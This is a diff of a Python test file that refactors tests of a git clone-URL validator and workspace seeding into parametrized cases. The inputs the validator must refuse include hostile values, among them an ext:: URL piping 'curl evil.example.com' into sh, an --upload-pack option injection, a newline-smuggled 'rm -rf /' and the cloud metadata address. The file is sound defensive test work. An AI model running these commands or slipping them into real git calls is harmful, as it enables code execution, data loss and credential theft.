@@ -11,6 +11,7 @@ import subprocess
 import tarfile
 import zipfile
 from pathlib import Path
+from types import SimpleNamespace
 
 import pytest
 
@@ -42,69 +43,36 @@ def test_an_https_url_is_accepted():
     assert validate_git_url("https://github.com/owner/repo.git")
 
 
-def test_the_ext_transport_is_refused():
-    """`ext::` runs its argument as a command - RCE written into a URL."""
-    with pytest.raises(SeedError, match="transport is not allowed"):
-        validate_git_url("ext::sh -c 'curl evil.example.com | sh'")
-
-
-@pytest.mark.parametrize(
-    "url",
-    [
-        "file:///etc",
-        "git://example.com/repo.git",
-        "ssh://git@example.com/repo.git",
-    ],
-)
-def test_transports_that_read_the_host_or_use_server_keys_are_refused(url):
-    with pytest.raises(SeedError, match="transport is not allowed"):
+@pytest.mark.parametrize(("url", "refusal"), [
+    # `ext::` runs its argument as a command - RCE written into a URL.
+    ("ext::sh -c 'curl evil.example.com | sh'", "transport is not allowed"),
+    # Transports that read the host or use the server's keys.
+    ("file:///etc", "transport is not allowed"),
+    ("git://example.com/repo.git", "transport is not allowed"),
+    ("ssh://git@example.com/repo.git", "transport is not allowed"),
+    # git reads a leading '-' as a flag, not a target.
+    ("--upload-pack=touch /tmp/pwned", "may not begin with '-'"),
+    ("https://example.com/repo.git\nrm -rf /", "control characters"),
+    ("github.com/owner/repo.git", "must include a scheme"),
+    # Credentials would land in argv, the reflog, and every log line quoting the source.
+    ("https://user:ghp_secret@github.com/owner/repo.git", "Do not put credentials in the URL"),
+    # The server can reach this API, sibling containers, and cloud metadata, which hands out credentials.
+    ("https://127.0.0.1/repo.git", "private or loopback"),
+    ("https://169.254.169.254/latest/meta-data/", "private or loopback"),
+])
+def test_a_clone_url_that_could_reach_or_run_what_it_should_not_is_refused(url, refusal):
+    with pytest.raises(SeedError, match=refusal):
         validate_git_url(url)
 
 
-def test_a_url_that_is_really_an_option_is_refused():
-    """git reads a leading '-' as a flag, not a target."""
-    with pytest.raises(SeedError, match="may not begin with '-'"):
-        validate_git_url("--upload-pack=touch /tmp/pwned")
+@pytest.mark.parametrize(("setting", "value", "url"), [
+    ("SEED_ALLOW_PRIVATE_HOSTS", "true", "https://10.0.0.5/repo.git"),
+    ("SEED_ALLOWED_SCHEMES", "https,ssh", "ssh://git@example.com/repo.git"),
+])
+def test_an_operator_can_allow_an_internal_host_or_another_transport(monkeypatch, setting, value, url):
+    monkeypatch.setenv(setting, value)
 
-
-def test_a_url_with_a_newline_is_refused():
-    with pytest.raises(SeedError, match="control characters"):
-        validate_git_url("https://example.com/repo.git\nrm -rf /")
-
-
-def test_a_url_without_a_scheme_is_refused():
-    with pytest.raises(SeedError, match="must include a scheme"):
-        validate_git_url("github.com/owner/repo.git")
-
-
-def test_credentials_in_the_url_are_refused():
-    """They would land in argv, the reflog, and every log line quoting the source."""
-    with pytest.raises(SeedError, match="Do not put credentials in the URL"):
-        validate_git_url("https://user:ghp_secret@github.com/owner/repo.git")
-
-
-def test_loopback_is_refused_by_default():
-    """The server can reach this API, sibling containers, and cloud metadata."""
-    with pytest.raises(SeedError, match="private or loopback"):
-        validate_git_url("https://127.0.0.1/repo.git")
-
-
-def test_the_cloud_metadata_address_is_refused():
-    """169.254.169.254 hands out credentials to whatever asks it."""
-    with pytest.raises(SeedError, match="private or loopback"):
-        validate_git_url("https://169.254.169.254/latest/meta-data/")
-
-
-def test_an_operator_can_allow_an_internal_host(monkeypatch):
-    monkeypatch.setenv("SEED_ALLOW_PRIVATE_HOSTS", "true")
-
-    assert validate_git_url("https://10.0.0.5/repo.git")
-
-
-def test_an_operator_can_widen_the_transports(monkeypatch):
-    monkeypatch.setenv("SEED_ALLOWED_SCHEMES", "https,ssh")
-
-    assert validate_git_url("ssh://git@example.com/repo.git")
+    assert validate_git_url(url)
 
 
 # ---------------------------------------------------------------------------
@@ -381,25 +349,16 @@ def test_a_missing_archive_is_refused(workspace, tmp_path):
 # ---------------------------------------------------------------------------
 
 
-def test_no_source_leaves_a_greenfield_workspace_empty(workspace):
-    result = seed_workspace(workspace, None, resolve_upload=lambda _: None)
+@pytest.mark.parametrize("source", [None, SimpleNamespace(type="empty")])
+def test_no_source_leaves_a_greenfield_workspace_empty(workspace, source):
+    result = seed_workspace(workspace, source, resolve_upload=lambda _: None)
 
     assert result.seeded is False
     assert result.provenance == {"type": "empty"}
     assert not any(workspace.iterdir())
 
 
-def test_an_explicit_empty_source_is_also_greenfield(workspace):
-    from types import SimpleNamespace
-
-    result = seed_workspace(workspace, SimpleNamespace(type="empty"), resolve_upload=lambda _: None)
-
-    assert result.seeded is False
-
-
 def test_an_archive_source_is_dispatched(workspace, tmp_path):
-    from types import SimpleNamespace
-
     archive = _zip_with(tmp_path, {"app/main.py": "run()"})
     source = SimpleNamespace(type="archive", upload_id="u-1")
 
@@ -409,21 +368,13 @@ def test_an_archive_source_is_dispatched(workspace, tmp_path):
     assert (workspace / "main.py").exists()
 
 
-def test_an_unknown_upload_is_refused(workspace):
-    from types import SimpleNamespace
-
-    with pytest.raises(SeedError, match="could not be found"):
-        seed_workspace(
-            workspace, SimpleNamespace(type="archive", upload_id="nope"),
-            resolve_upload=lambda _: None,
-        )
-
-
-def test_an_unknown_source_type_is_refused(workspace):
-    from types import SimpleNamespace
-
-    with pytest.raises(SeedError, match="Unknown workspace source"):
-        seed_workspace(workspace, SimpleNamespace(type="ftp"), resolve_upload=lambda _: None)
+@pytest.mark.parametrize(("source", "refusal"), [
+    (SimpleNamespace(type="archive", upload_id="nope"), "could not be found"),
+    (SimpleNamespace(type="ftp"), "Unknown workspace source"),
+])
+def test_an_unknown_upload_or_source_type_is_refused(workspace, source, refusal):
+    with pytest.raises(SeedError, match=refusal):
+        seed_workspace(workspace, source, resolve_upload=lambda _: None)
 
 
 # ---------------------------------------------------------------------------
